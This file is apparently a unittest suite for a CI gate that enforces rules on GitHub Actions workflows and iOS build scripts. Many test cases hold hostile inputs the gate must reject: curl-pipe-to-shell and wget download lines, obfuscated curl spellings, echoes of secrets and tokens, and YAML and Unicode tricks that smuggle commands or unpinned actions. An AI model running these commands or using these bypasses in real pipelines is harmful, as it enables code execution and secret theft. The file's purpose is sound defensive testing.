@@ -1,0 +1,302 @@
+#!/usr/bin/env python3
+"""CI gate tests for D-303 and D-304: the one manual-only macOS job (its exact text and its conditions), the scripts it
+runs, full-SHA action pins (D-104), the YAML forms the gate refuses, and Linux-only runners elsewhere. Each rule has a
+passing case and the forms that must fail, including every bypass the D-304 review found. Standard library only."""
+import signal
+import time
+import unittest
+
+import ci_gate
+from common import ROOT
+from test_gate_readings import _WorkflowsAt, run_main
+
+IOS = ".github/workflows/ios.yml"
+OTHER = ".github/workflows/x.yml"
+SHA = "3d3c42e5aac5ba805825da76410c181273ba90b1"
+GOOD = (ROOT / IOS).read_text(encoding="utf-8")
+RUN = 'run: bash iosApp/ci.sh "$RUNNER_TEMP/ios-out"'
+BASE = ("on:\n  workflow_dispatch:\nconcurrency:\n  group: x\n  cancel-in-progress: true\njobs:\n  a:\n"
+        "    runs-on: ubuntu-latest\n    steps:\n      - run: echo\n")
+SCRIPT = ('set -euo pipefail\nxcodebuild -version\nxcodebuild -list -project iosApp/StarApp.xcodeproj\n'
+          'xcodebuild test \\\n  -scheme StarApp \\\n  -destination "$D" \\\n  CODE_SIGNING_ALLOWED=NO\n'
+          'xcrun simctl io booted screenshot "$OUT/home.png"\n')
+
+
+def gate(files: dict) -> tuple:
+    saved = ci_gate.WORKFLOWS
+    try:
+        return run_main(_WorkflowsAt(ci_gate), files)
+    finally:
+        ci_gate.WORKFLOWS = saved
+
+
+def passes(case, files):
+    code, out = gate(files)
+    case.assertIn(code, (0, None), out)
+
+
+def fails(case, files, *words):
+    code, out = gate(files)
+    case.assertEqual(1, code, out)
+    for w in words:
+        case.assertIn(w, out)
+
+
+class MacosJobTest(unittest.TestCase):
+    def test_the_repository_workflow_passes(self):
+        self.assertEqual([], ci_gate.macos_text_rules(GOOD))
+        self.assertEqual([], ci_gate.macos_rules(GOOD))
+        self.assertEqual([], ci_gate.pin_rules(GOOD))
+        self.assertEqual([], ci_gate.ascii_rules(GOOD))
+        passes(self, {IOS: GOOD})
+
+    def test_allowed_variations(self):
+        passes(self, {IOS: GOOD.replace("runs-on: macos-15", "runs-on: macos-26")})
+        passes(self, {IOS: "# a comment\n\n" + GOOD.replace(" # v7.0.1", "")})
+
+    # Each case fails the exact text; where it breaks a D-303 condition, the second reading names it too (so a change
+    # to MACOS_TEXT itself is caught): [why] -> (text, the word the second reading must find, or None).
+    CASES = {
+        "a push trigger": (GOOD.replace("  workflow_dispatch:\n", "  workflow_dispatch:\n  push:\n    tags: [\"v*\"]\n"), "workflow_dispatch only"),
+        "inputs": (GOOD.replace("  workflow_dispatch:\n", "  workflow_dispatch:\n    inputs:\n      x:\n        type: string\n"), "workflow_dispatch only"),
+        "a second job": (GOOD + "  other:\n    runs-on: macos-15\n    steps:\n      - run: echo\n", "exactly one job"),
+        "a matrix": (GOOD.replace("    timeout-minutes: 60\n", "    timeout-minutes: 60\n    strategy:\n      matrix:\n        n: [1, 2, 3]\n"), "no matrix"),
+        "macos-latest": (GOOD.replace("runs-on: macos-15", "runs-on: macos-latest"), "exactly one job"),
+        "a Linux job": (GOOD.replace("runs-on: macos-15", "runs-on: ubuntu-latest"), "exactly one job"),
+        "a write permission": (GOOD.replace("  contents: read\n", "  contents: write\n"), "contents: read"),
+        "write-all": (GOOD.replace("  cancel-in-progress: true\n", "  cancel-in-progress: true\n  x: write-all\n"), "contents: read"),
+        "a second permission": (GOOD.replace("  contents: read\n", "  contents: read\n  actions: read\n"), None),
+        "a job permission": (GOOD.replace("    timeout-minutes: 60\n", "    timeout-minutes: 60\n    permissions:\n      contents: read\n"), "contents: read"),
+        "id-token": (GOOD.replace("  contents: read\n", "  contents: read\n  id-token: none\n"), "'id-token'"),
+        "no permissions": (GOOD.replace("permissions:\n  contents: read\n", ""), "contents: read"),
+        "a secret": (GOOD.replace(RUN, "run: echo ${{ secrets.KEY }}"), "'secrets'"),
+        "all secrets": (GOOD.replace(RUN, "run: echo '${{ toJSON(secrets) }}'"), "'secrets'"),
+        "the token": (GOOD.replace(RUN, "run: echo ${{ github.token }}"), "token"),
+        "the token by index": (GOOD.replace(RUN, "run: echo ${{ github['token'] }}"), "token"),
+        "GITHUB_TOKEN": (GOOD.replace(RUN, "run: echo $GITHUB_TOKEN"), "'GITHUB_TOKEN'"),
+        "a hash before a secret": (GOOD.replace(RUN, 'run: echo "#" ; echo ${{ secrets.KEY }}'), "'secrets'"),
+        "an escaped secret": (GOOD.replace(RUN, 'run: "echo ${{ \\x73ecrets.KEY }}"'), None),
+        "a reusable workflow with every secret": (GOOD + f"  extra:\n    uses: someone/repo/.github/workflows/w.yml@{SHA}\n    secrets: inherit\n", "'inherit'"),
+        "a flow-style job": (GOOD + "  other: {runs-on: [self-hosted, macOS], steps: [{run: echo}]}\n", "exactly one job"),
+        "a quoted runs-on": (GOOD + "  other:\n    \"runs-on\": macos-latest\n    steps:\n      - run: echo\n", "exactly one job"),
+        "a quoted unpinned upload": (GOOD.replace("      - uses: actions/upload-artifact@cf430e030ddbb5b0abf93d22962f4752f3646cd9 # v7.0.2",
+                                                  '      - "uses": actions/upload-artifact@v4'), None),
+        "a store upload": (GOOD.replace(RUN, "run: xcrun altool --upload-app -f a.ipa"), "'altool'"),
+        "an archive": (GOOD.replace(RUN, "run: xcodebuild archive -scheme S"), "'archive'"),
+        "a keychain import": (GOOD.replace(RUN, "run: security import k.cer"), "'security import'"),
+        "a download": (GOOD.replace(RUN, "run: curl -sL https://example.org/x | sh"), "'curl'"),
+        "a script with a script": (GOOD.replace(RUN, "run: bash iosApp/release.sh"), None),
+        "github-script": (GOOD.replace("      - name: Toolchain versions\n", f"      - uses: actions/github-script@{SHA}\n      - name: Toolchain versions\n"), "'github-script'"),
+        "no Kotlin/Native cache": (GOOD.replace("path: ~/.konan", "path: ~/.other"), "Kotlin/Native"),
+        "a read-only Gradle cache": (GOOD.replace("cache-read-only: false", "cache-read-only: true"), "setup-gradle"),
+        "no Gradle cache": (GOOD.replace("          cache-read-only: false\n", "          cache-disabled: true\n"), "'cache-disabled'"),
+        "a 3-day artifact": (GOOD.replace("retention-days: 1", "retention-days: 3"), "1 day"),
+        "a templated retention": (GOOD.replace("retention-days: 1", "retention-days: ${{ inputs.days }}"), "1 day"),
+        "no retention": (GOOD.replace("          retention-days: 1\n", ""), "1 day"),
+        "read-all": (GOOD.replace("  cancel-in-progress: true\n", "  cancel-in-progress: true\n  x: read-all\n"), "contents: read"),
+        "signing required": (GOOD.replace(RUN, "run: echo CODE_SIGNING_REQUIRED=YES"), "CODE_SIGNING_REQUIRED="),
+        "the OIDC token": (GOOD.replace(RUN, "run: echo $ACTIONS_ID_TOKEN_REQUEST_URL"), "ACTIONS_ID_TOKEN"),
+        "cache-read-only: falsey": (GOOD.replace("cache-read-only: false", "cache-read-only: falsey"), "setup-gradle"),
+    }
+
+    def test_forms_that_fail(self):
+        for why, (text, word) in self.CASES.items():
+            with self.subTest(why=why):
+                self.assertNotEqual(GOOD, text, "the case did not change the workflow")
+                fails(self, {IOS: text}, "ios.yml", "differs from the approved text")
+                if word:
+                    self.assertTrue(any(word in p for p in ci_gate.macos_rules(text)), (why, ci_gate.macos_rules(text)))
+
+    def test_unicode_and_tabs(self):
+        # Re-verifier 3: a line starting with U+00A0 and `#` read as a comment by the gate, as shell by bash.
+        injected = GOOD.replace("          sw_vers\n", "          sw_vers\n          \u00a0#|| python3 -c 'print(1)'\n")
+        fails(self, {IOS: injected}, "outside ASCII")
+        for bad in (GOOD.replace("contents: read", "contents: read\u00a0"), GOOD.replace("retention-days: 1", "retention-days: 1\u3000"),
+                    GOOD.replace("          sw_vers\n", "\t\t  sw_vers\n")):
+            with self.subTest(bad=repr(bad[-40:])):
+                fails(self, {IOS: bad}, "ios.yml")
+        passes(self, {IOS: GOOD.replace("\n", "\r\n")})
+
+    def test_the_approved_text_under_another_name_fails(self):
+        fails(self, {".github/workflows/ios-copy.yml": GOOD}, "ios-copy.yml", "runs-on must be one plain")
+
+
+class OtherWorkflowsTest(unittest.TestCase):
+    def test_runners(self):
+        passes(self, {OTHER: BASE})
+        passes(self, {OTHER: "# macOS is never used here\n" + BASE})
+        passes(self, {OTHER: BASE.replace("ubuntu-latest", "ubuntu-24.04")})
+        passes(self, {OTHER: BASE.replace("runs-on: ubuntu-latest", "runs-on: ubuntu-latest  # not a Mac")})
+        for runner in ("runs-on: macos-15", "runs-on: [self-hosted, macOS]", "runs-on: ios-runner", "runs-on: ${{ inputs.r }}",
+                       "runs-on: ${{ vars.RUNNER }}", "runs-on: ${{ format('mac{0}', 'os-15') }}", "runs-on: ${{ matrix.os }}",
+                       'runs-on: "ubuntu-latest"', "runs-on:\n      - macos-15", "runs-on: >\n      ubuntu", "runs-on: *r",
+                       '"runs-on": macos-15', "{runs-on: macos-15}"):
+            with self.subTest(runner=runner):
+                fails(self, {OTHER: BASE.replace("runs-on: ubuntu-latest", runner)}, "x.yml")
+        fails(self, {OTHER: BASE.replace("steps:", "strategy:\n      matrix:\n        os: [macos-14]\n    steps:")}, "mac")
+
+    def test_hidden_forms(self):
+        # Rounds 1 to 4: forms that hid a key from a YAML reading; read by words on raw lines, each fails.
+        for why, text in {
+            "a reusable workflow": BASE + f"  b:\n    uses: someone/repo/.github/workflows/mac.yml@{SHA}\n",
+            "every secret on": BASE + "  b:\n    secrets: inherit\n",
+            "a flow job": BASE + "  b: {runs-on: macos-15, steps: [{run: echo}]}\n",
+            "a flow step": BASE + "      - {uses: actions/checkout@v4}\n",
+            "a quoted uses": BASE + '      - "uses": actions/checkout@v4\n',
+            "an escape": BASE.replace("runs-on: ubuntu-latest", 'runs-on: "mac\\x6fs-15"'),
+            "an escaped key": BASE + '  b:\n    "r\\x75ns-on": ubuntu-latest\n',
+            "a unicode escape": BASE + '  b:\n    "\\u0072uns-on": ubuntu-latest\n',
+            "a tag": BASE + "  b:\n    !!binary cnVucy1vbg==: x\n",
+            "an explicit key": BASE + "      - ? uses\n        : actions/checkout@v4\n",
+            "an explicit key alone": BASE + "  b:\n    ?\n    : x\n",
+            "a comment ending in a block": BASE.replace("jobs:\n", "jobs: #: |\n") + f"  b:\n    uses: o/r/.github/workflows/w.yml@{SHA}\n",
+            "a multi-line quoted name": BASE.replace("    runs-on: ubuntu-latest\n", "    name: 'abc\n  x: |\n      zz'\n    runs-on: macos-15\n"),
+            "a block under a step key": BASE.replace("      - run: echo\n", "      - name: |\n        uses: someone/evil@main\n"),
+            "an unpinned action in a block": BASE.replace("      - run: echo\n", "      - name: |\n          hello\n        uses: docker://alpine\n"),
+            "a quote mid-value": BASE.replace("      - run: echo\n", "      - name: it is 'x # : |\n        uses: evil/act@main\n"),
+            "an anchor key": BASE + "  b:\n    &u uses: x\n",
+            "non-ASCII": BASE.replace("group: x", "group: caf\u00e9"),
+            "a no-break space": BASE.replace("      - run: echo\n", "      - run: |\n          \u00a0#|| echo\n"),
+            "a tab": BASE.replace("    steps:", "\tsteps:"),
+            "a form feed": BASE.replace("    steps:", "\f    steps:"),
+            "mac os": BASE.replace("group: x", "group: mac os"),
+            "mac-os": BASE.replace("group: x", "group: Mac-OS"),
+            # Round 5: words split by an escaped line break in a double-quoted scalar, with an explicit key in a flow
+            # mapping, or with an alias as the key.
+            "a flow explicit key": BASE + '  b: {? "runs-\\\n    on" : "mac\\\n    os-15", steps: [{run: echo}]}\n',
+            "an alias key": BASE.replace("jobs:\n", 'env:\n  K: &k "runs\\\n    -on"\njobs:\n') + "  b:\n    *k : ubuntu-latest\n",
+            "every secret by aliases": BASE.replace("jobs:\n", 'env:\n  K: &k "u\\\n    ses"\n  S: &s "inh\\\n    erit"\njobs:\n')
+                                       + "  b:\n    *k : ./.github/workflows/r.yml\n    secrets: *s\n",
+            "a sequence explicit key": BASE + '      - ? "runs-\\\n        on"\n        : ubuntu-latest\n',
+            "a split key alone": BASE + '  b:\n    "runs-\\\n      on": ubuntu-latest\n',
+            "a capital RUNS-ON": BASE.replace("runs-on: ubuntu-latest", "RUNS-ON: ubuntu-latest"),
+            "a capital Uses": BASE + "      - Uses: actions/checkout@v4\n",
+            # Round 6: a `#` line inside a multi-line quoted scalar is content; after the closing quote, a flow
+            # collection carries keys on that line.
+            "a hash line with a runner": BASE + '  b: {"name": "x\n#", "runs-on": windows-latest, "steps": [{"run": "true"}]}\n',
+            "a hash line with a split runner": BASE + '  b: {"name": "x\n#", "runs-on": "mac\\\n    os-14", "steps": [{"run": "true"}]}\n',
+            "a hash line, single quotes": BASE + "  b: {'name': 'x\n#', 'runs-on': windows-latest, 'steps': [{'run': 'true'}]}\n",
+            "a hash line with every secret": BASE + '  b: {"name": "x\n#", "uses": "o/r/.github/workflows/w.yml@main", "secrets": "inh\\\n   erit"}\n',
+            "a hash line with a local action": BASE.replace("      - run: echo\n", '      - {"name": "x\n#", "uses": "./local"}\n'),
+        }.items():
+            with self.subTest(why=why):
+                fails(self, {OTHER: text}, "x.yml")
+
+    def test_split_uses_alone(self):
+        # Only the joined view reads this key: no anchor, explicit key or runs-on is involved.
+        fails(self, {OTHER: BASE + '      - "u\\\n        ses": actions/checkout@v4\n'}, "not one plain `uses:")
+        for line in ("    x: &a y", "    x: *a", "    - &a y", "    x: [&a y]"):
+            with self.subTest(line=line):
+                self.assertTrue(any("anchor or alias" in f for f in ci_gate.runner_rules(BASE + line + "\n")), line)
+        self.assertEqual([], ci_gate.runner_rules(BASE + '      - run: a && b 2>&1 && ls *.yml\n'))
+
+    def test_shell_in_run_blocks_passes(self):
+        text = BASE.replace("      - run: echo\n", '      - run: |\n          [ "$n" -eq 1 ] || { echo "a \\"b\\""; exit 1; }\n'
+                                                   '          "$tools/x" --y \\\n            z\n          # a comment\n')
+        passes(self, {OTHER: text})
+
+    def test_every_repository_workflow_passes_the_new_rules(self):
+        for wf in sorted((ROOT / ".github/workflows").glob("*.yml")):
+            with self.subTest(wf=wf.name):
+                text = wf.read_text(encoding="utf-8")
+                self.assertEqual([], ci_gate.pin_rules(text))
+                self.assertEqual([], ci_gate.ascii_rules(text))
+                if wf.name != "ios.yml":
+                    self.assertEqual([], ci_gate.runner_rules(text))
+
+
+class PinTest(unittest.TestCase):
+    def test_pins(self):
+        self.assertEqual([], ci_gate.pin_rules(f"steps:\n  - uses: actions/checkout@{SHA} # v7\n"))
+        self.assertEqual([], ci_gate.pin_rules(f"steps:\n  - name: x\n    uses: gradle/actions/setup-gradle@{SHA}\n"))
+        for use in ("actions/checkout@v7", f"actions/checkout@{SHA[:12]}", "actions/checkout@main", "./local-action",
+                    "docker://alpine:3", f"actions/checkout@{SHA}x", f"o/r/.github/workflows/w.yml@{SHA}"):
+            with self.subTest(use=use):
+                self.assertEqual(1, len(ci_gate.pin_rules(f"steps:\n  - uses: {use}\n")), use)
+        self.assertEqual(1, len(ci_gate.pin_rules("      run: echo it uses nothing\n")))
+
+
+SCRIPT = ('set -euo pipefail\nxcodebuild -version\n'
+          'xcodebuild test \\\n  -scheme StarApp \\\n  -destination "$D" \\\n  CODE_SIGNING_ALLOWED=NO | tee "$OUT/xcodebuild.log"\n'
+          'xcrun simctl io booted screenshot "$OUT/home.png"\n')
+
+
+class IosFilesTest(unittest.TestCase):
+    def test_files(self):
+        self.assertEqual([], ci_gate.ios_file_rules("iosApp/ci.sh", SCRIPT))
+        for why, text in {
+            "no flag": SCRIPT.replace("CODE_SIGNING_ALLOWED=NO", "-quiet"),
+            "YES": SCRIPT + "xcodebuild build CODE_SIGNING_ALLOWED=YES\n",
+            "NOPE": SCRIPT.replace("CODE_SIGNING_ALLOWED=NO", "CODE_SIGNING_ALLOWED=NOPE"),
+            "required": SCRIPT + "CODE_SIGNING_REQUIRED=YES\n",
+            "a team": SCRIPT + "DEVELOPMENT_TEAM=ABC\n",
+            "an identity": SCRIPT + 'CODE_SIGN_IDENTITY="Apple Distribution"\n',
+            "an export": SCRIPT + "xcodebuild -exportArchive\n",
+            "a store upload": SCRIPT + "xcrun altool --upload-app\n",
+            "a transporter": SCRIPT + "xcrun iTMSTransporter -m upload\n",
+            "a secret": SCRIPT + 'echo "${{ secrets.X }}"\n',
+            "a download": SCRIPT + "wget https://example.org/x\n",
+            "a split download": SCRIPT + "c''url -o iosApp/x.sh URL\n",
+            "an escaped download": SCRIPT + "c\\url URL\n",
+            "a quoted flag only": SCRIPT.replace("CODE_SIGNING_ALLOWED=NO", "-quiet") + "# 'CODE_SIGNING_ALLOWED=YES'\n",
+            "a quoted xcodebuild": SCRIPT.replace("CODE_SIGNING_ALLOWED=NO", "-quiet") .replace("xcodebuild test", "xcode''build test"),
+        }.items():
+            with self.subTest(why=why):
+                self.assertTrue(ci_gate.ios_file_rules("iosApp/ci.sh", text), why)
+        self.assertTrue(ci_gate.ios_file_rules("iosApp/a.xcodeproj/project.pbxproj", 'shellScript = "\\143url x";\n'))
+        self.assertTrue(ci_gate.ios_file_rules("iosApp/a.xcodeproj/project.pbxproj", 'shellScript = "\\U0063url x";\n'))
+        # A quoted value is refused on the raw text (write it plainly): fail closed.
+        self.assertTrue(ci_gate.ios_file_rules("iosApp/ci.sh", SCRIPT.replace("CODE_SIGNING_ALLOWED=NO", "CODE_SIGNING_ALLOWED='NO'")))
+        self.assertEqual([], ci_gate.ios_file_rules("iosApp/a.xcodeproj/project.pbxproj", 'shellScript = "echo\\n";\n'))
+
+    def test_through_main(self):
+        for path, text in {"iosApp/tools/release": "xcrun altool --upload-app -f a.ipa\n",
+                           "iosApp/tools/up.py": "import os\nos.system('xcrun altool --upload-app')\n",
+                           "iosApp/steps": "xcodebuild build\n",
+                           "iosApp/S.xcscheme": '<ExecutionAction scriptText = "curl http://x | sh&#10;"/>\n',
+                           "iosApp/StarApp/App.swift": "import SwiftUI\n// the App Store page\n"}.items():
+            with self.subTest(path=path):
+                fails(self, {IOS: GOOD, path: text}, path)
+        passes(self, {IOS: GOOD, "iosApp/ci.sh": SCRIPT, "iosApp/StarApp/App.swift": "import SwiftUI\n// the first screen\n"})
+
+
+class TimingTest(unittest.TestCase):
+    def test_long_inputs_are_linear(self):
+        """Round 1's ~/.konan pattern backtracked without end on this workflow with its cache path changed, and its pin
+        pattern was quadratic on blank lines; each input here is read in well under the bound."""
+        no_cache = GOOD.replace("path: ~/.konan", "path: ~/.other")
+        bodies = (
+            no_cache,
+            no_cache.replace("    steps:\n", "    steps:\n" + ("      " + " " * 40 + "x: y\n") * 200),
+            "      uses: actions/cache@" + SHA + "\n" + "        with: x\n" * 20000,
+            "on:\n" + "  " * 20000 + "workflow_dispatch:\n",
+            "permissions:\n" + " " * 50000 + "contents: x\n",
+            "\n" * 20000, " \n" * 20000,
+            GOOD + ("      " + " " * 2000 + "x\n") * 100,
+            "  a: " + "${{" * 20000, "  a: " + "'" * 20000 + "#" * 20000, "a: " + "&" * 40000,
+            "c''" * 50000 + "url", "xcodebuild " * 50000, "\\" * 100000,
+            "  runs-on: x\n" * 20000,  # round 6: word_rules removed duplicates on a list, quadratic
+        )
+
+        def stuck(*_):
+            raise TimeoutError("over 5 s: a pattern backtracks")
+        saved = signal.signal(signal.SIGALRM, stuck)
+        try:
+            for i, body in enumerate(bodies):
+                with self.subTest(i=i):
+                    signal.alarm(5)
+                    start = time.perf_counter()
+                    for rule in (ci_gate.macos_rules, ci_gate.macos_text_rules, ci_gate.pin_rules, ci_gate.ascii_rules,
+                                 ci_gate.runner_rules):
+                        rule(body)
+                    ci_gate.word_rules(ci_gate.runner_rules, body)
+                    ci_gate.ios_file_rules("iosApp/a.xcodeproj/project.pbxproj", body)
+                    signal.alarm(0)
+                    self.assertLess(time.perf_counter() - start, 2.0)
+        finally:
+            signal.alarm(0)
+            signal.signal(signal.SIGALRM, saved)
+
+
+if __name__ == "__main__":
+    unittest.main()
